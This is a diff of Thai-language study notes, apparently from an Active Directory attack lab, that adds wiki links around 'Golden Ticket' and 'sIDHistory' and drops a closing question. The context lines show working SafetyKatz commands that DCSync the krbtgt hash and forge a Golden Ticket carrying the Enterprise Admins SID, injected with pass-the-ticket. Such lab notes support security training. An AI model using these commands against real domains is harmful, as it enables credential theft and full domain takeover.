@@ -116,7 +116,7 @@ SafetyKatz.exe "lsadump::dcsync /user:dcorp\krbtgt" "exit"
 
 ---
 
-**ขั้นที่ 2 — Forge Golden Ticket ใส่ sIDHistory ของ Enterprise Admins**
+**ขั้นที่ 2 — Forge [[Golden Ticket]] ใส่ [[sIDHistory]] ของ Enterprise Admins**
 
 ```powershell
 SafetyKatz.exe "kerberos::golden /user:Administrator /domain:dollarcorp.moneycorp.local /sid:S-1-5-21-719815819-3726368948-3917688648 /sids:S-1-5-21-335606122-960912869-3279953914-519 /krbtgt:4e9815869d2090ccfca61c1fe0d23986 /ptt" "exit"
@@ -154,4 +154,3 @@ krbtgt     → ง่ายกว่า Forge Golden Ticket ได้เลย
 
 ---
 
-อยากไปดูกลุ่มที่ 2 ข้าม Forest อื่นต่อเลยไหมครับ?
